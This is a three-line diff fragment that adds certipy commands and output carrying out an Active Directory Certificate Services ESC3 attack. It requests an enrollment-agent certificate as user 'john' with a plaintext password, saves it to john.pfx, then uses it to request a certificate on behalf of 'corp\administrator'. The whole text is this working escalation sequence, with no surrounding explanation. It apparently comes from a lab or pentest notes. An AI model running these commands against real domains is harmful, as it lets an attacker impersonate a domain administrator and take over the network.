@@ -1,0 +1,3 @@
+$ certipy req 'corp.local/john:Passw0rd!@ca.corp.local' -ca 'corp-CA' -template 'ESC3'
+[*] Saved certificate and private key to 'john.pfx'
+certipy req 'corp.local/john:Passw0rd!@ca.corp.local' -ca 'corp-CA' -template 'User' -on-behalf-of 'corp\administrator' -pfx 'john.pfx'
